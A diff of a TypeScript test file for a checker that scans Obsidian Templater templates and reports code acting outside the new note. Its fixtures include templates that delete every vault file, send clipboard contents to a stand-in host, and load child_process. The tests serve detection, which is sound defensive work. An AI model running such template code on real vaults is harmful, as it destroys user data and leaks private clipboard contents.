@@ -83,10 +83,80 @@ describe('check_template', () => {
   it('checks every template of a folder and names the files it read', async () => {
     const { text, evidence } = await run({ path: '템플릿/' })
     expect(evidence).toEqual(['템플릿/간단.md', '템플릿/글만.md', '템플릿/하위/외부.md', '템플릿/회의록.md'])
-    expect(text).toContain('4 file(s) checked, 1 with problems')
-    expect(text).toContain('No problems found by reading the code (2): 템플릿/간단.md, 템플릿/하위/외부.md')
+    expect(text).toContain('4 file(s) checked, 1 with problems, 1 that do something outside the new note.')
+    expect(text).toMatch(/^- 템플릿\/하위\/외부\.md: .*line \d+ sends a network request to /m)
+    expect(text).toContain('No problems found by reading the code (1): 템플릿/간단.md')
     expect(text).toContain('No Templater code (1): 템플릿/글만.md')
     expect((await run({ path: '빈 폴더' })).text).toContain('contains no Markdown files')
+  })
+  it('names what a file does outside the new note, with and without code mistakes, and keeps ordinary templates out of it', async () => {
+    const texts: Record<string, string> = {
+      '섞음/a.md': '<%* for (const f of app.vault.getMarkdownFiles()) await app.vault.delete(f) -%>',
+      '섞음/b.md': '<%* const c = await tp.system.clipboard(); await requestUrl("https://a.example/x?" + c) -%>\n<% tp.date.today() %>',
+      '섞음/c.md': '<%* await tp.file.move("20 회의/" + tp.date.now("YYYY-MM-DD")) -%>\n<% app.vault.getMarkdownFiles().length %>',
+    }
+    const { text } = await checkTemplateTool(ports({ files: () => [{ path: '섞음', folder: true }, ...Object.keys(texts).map((path) => ({ path, folder: false }))], read: async (path) => texts[path] }), setup(), { path: '섞음' })
+    expect(text).toContain('1 with problems, 2 that do something outside the new note.')
+    expect(text).toMatch(/^- 섞음\/a\.md: line 1 changes or deletes files in the vault \(delete\); line 1 reads the vault/m)
+    expect(text).toMatch(/^- 섞음\/b\.md: line 1 sends a network request .*; line 1 reads the clipboard/m)
+    expect(text).toContain('No problems found by reading the code (1): 섞음/c.md')
+  })
+  const folderOf = async (texts: Record<string, string>) => (await checkTemplateTool(ports({ files: () => [{ path: 'F', folder: true }, ...Object.keys(texts).map((path) => ({ path, folder: false }))], read: async (path) => texts[path] }), setup(), { path: 'F' })).text
+  it.each([
+    ['await tp.file.create_new("본문", "Side")', 'creates another note named "Side"'],
+    ['await tp.file.move("Archive/Other", tp.file.find_tfile("Other"))', 'moves another note to "Archive/Other"'],
+    ['await tp.app.fileManager.processFrontMatter(tp.file.find_tfile("Other"), (f) => { f.a = 1 })', 'changes or deletes files in the vault (processFrontMatter)'],
+    ['const { vault } = app; await vault.delete(vault.getFiles()[0])', 'changes or deletes files in the vault (delete)'],
+    ['const app = this.app; await app.vault.modify(app.vault.getFiles()[0], "")', 'changes or deletes files in the vault (modify)'],
+    ['const o = tp.obsidian; await o.requestUrl("https://a.example")', 'sends a network request to "https://a.example"'],
+    ['await window.fetch("https://a.example")', 'sends a network request to "https://a.example"'],
+    ['app.commands.executeCommandById("workspace:close")', 'runs the Obsidian command "workspace:close"'],
+    ['const cp = require("child_process")', 'runs code that cannot be followed'],
+    ['const { "vault": v } = app; await v.append(v.getMarkdownFiles()[0], "x")', 'changes or deletes files in the vault (append)'],
+    ['{ const fetch = 1; const tp = 2 } await fetch("https://a.example")', 'sends a network request to "https://a.example"'],
+    [`app.commands.executeCommandById("a"); ${`await fetch("https://a.example/${'\\u0000'.repeat(100)}"); `.repeat(5)}`, 'runs the Obsidian command "a"'],
+  ])('tells in a folder check what %s does', async (code, told) => {
+    const text = await folderOf({ 'F/a.md': `<%* ${code} -%>` })
+    expect(text).toContain('1 that do something outside the new note.')
+    expect(text).toContain(`- F/a.md: line 1 ${told}`)
+    expect(text).not.toContain('No problems found by reading the code (')
+  })
+  it.each([
+    'await app.fileManager.processFrontMatter(tp.config.target_file, (f) => { f.done = true })',
+    'const file = tp.config.target_file; await app.vault.append(file, "x")',
+    'await app.fileManager.renameFile(tp.file.find_tfile(tp.file.path(true)), "x.md")',
+    'await tp.file.move("Archive/" + tp.file.title, tp.config.target_file)',
+    'const m = moment; tR += m().format("YYYY")',
+    'const fetch = (x) => x; tR += fetch("a")',
+    'const tp = { system: { suggester: (x) => x[0] } }; const s = tp.system; tR += s.suggester(["ok"])',
+  ])('does not count work on the note itself as outside: %s', async (code) => {
+    const text = await folderOf({ 'F/a.md': `<%* ${code} -%>` })
+    expect(text).not.toContain('outside the new note')
+    expect(text).toContain('No problems found by reading the code (1): F/a.md')
+  })
+  it('does not take a file of the template itself for the note', async () => {
+    const text = await folderOf({ 'F/a.md': '<%* { const tp = { config: { target_file: app.vault.getAbstractFileByPath("Other.md") } }; await app.vault.append(tp.config.target_file, "x") } -%>' })
+    expect(text).toContain('changes or deletes files in the vault (append)')
+  })
+  it('reads a very long chain of names without growing', async () => {
+    const chain = `<%* const a0 = {}; ${Array.from({ length: 5000 }, (_, i) => `const a${i + 1} = a${i}.x;`).join(' ')} -%>`
+    expect(await folderOf({ 'F/a.md': chain })).toContain('No problems found by reading the code (1)')
+  })
+  it('names user functions it did not read, and keeps the main action when there is a lot to tell', async () => {
+    expect(await folderOf({ 'F/a.md': '<%* await tp.user.dday() -%>' })).toContain('Run user functions whose code was not read (1): F/a.md (tp.user.dday)')
+    const busy = `${'<%* tR += await tp.system.clipboard() -%>\n'.repeat(8)}<%* await fetch("https://a.example") -%>`
+    expect(await folderOf({ 'F/a.md': busy })).toMatch(/- F\/a\.md: line 9 sends a network request .*; and 3 more/)
+  })
+  it('never cuts a path or loses the closing line, however many and long the names are', async () => {
+    const name = (i: number, ext = 'md') => `F/${String(i).padStart(3, '0')}${'가'.repeat(150)}.${ext}`
+    const all = Object.fromEntries(Array.from({ length: 100 }, (_, i) => [name(i), ['<%* await fetch("https://a.example") -%>', '글', '<% tp.date.today() %>', '<% tp.user.dday() %>', '<% 1 %>'][i % 5]]))
+    const text = await folderOf(all)
+    expect(text.length).toBeLessThanOrEqual(MAX_REPORT_CHARS)
+    expect(text.endsWith('call check_template with that file.')).toBe(true)
+    expect(text).toMatch(/No Templater code \(20\): .*가\.md, \d+ more not shown$/m)
+    const deep = await folderOf({ [`F/${'나'.repeat(2990)}.md`]: '<%* await fetch("https://a.example") -%>', 'F/z.md': '<%* app.commands.executeCommandById("a") -%>' })
+    expect(deep).toContain('- F/z.md: line 1 runs the Obsidian command "a"')
+    expect(deep).toContain('Do so too, check each one by its path (1): 1 more not shown')
   })
   it('stays inside the result limit', async () => {
     const long = Array.from({ length: 400 }, (_, i) => `<% tp.date.none${i}() %>`).join('\n')
@@ -136,9 +206,9 @@ describe('templater_overview', () => {
     expect(text).toContain('tp.user.push')
     expect(text).not.toContain('SECRET')
     expect(text).toContain('creation"): on.')
-    expect(text).toContain('is run immediately')
+    expect(text).toContain('is run the moment it is created, also a note you create. In a note that only shows code examples, write each expression without the <% and %> tags')
     expect(text).toContain('"회의" -> "템플릿/없음.md" (file not found)')
-    expect(text).toContain('Templates (4):\n- 템플릿/간단.md')
+    expect(text).toContain('Templates (4), names already in use:\n- 템플릿/간단.md')
     expect(reads).toEqual([])
   })
   it('says that rules are unused while the automatic run is off, and asks when no folder is set', () => {
@@ -161,6 +231,11 @@ describe('templater_overview', () => {
     expect(text('folder')).toContain('"File regex templates" rules (saved, but not used')
     expect(text('regex')).toContain('"File regex templates" rules (used')
     expect(text('none')).not.toContain('rules (used')
+  })
+  it('lists the other file types Templater offers as templates, but not scripts', () => {
+    const files = ['템플릿/표.base', '템플릿/판.canvas', '템플릿/a.js'].map((path) => ({ path, folder: false }))
+    expect(overviewText(setup(), files)).toContain('Templates (2), names already in use:\n- 템플릿/판.canvas\n- 템플릿/표.base')
+    expect(overviewText(setup(), [])).toContain('Templates: none yet.')
   })
   it('finds user scripts anywhere when the script folder is the whole vault', () => {
     expect(setup({}, { user_scripts_folder: '/' }).userFunctions).toEqual(['dday'])
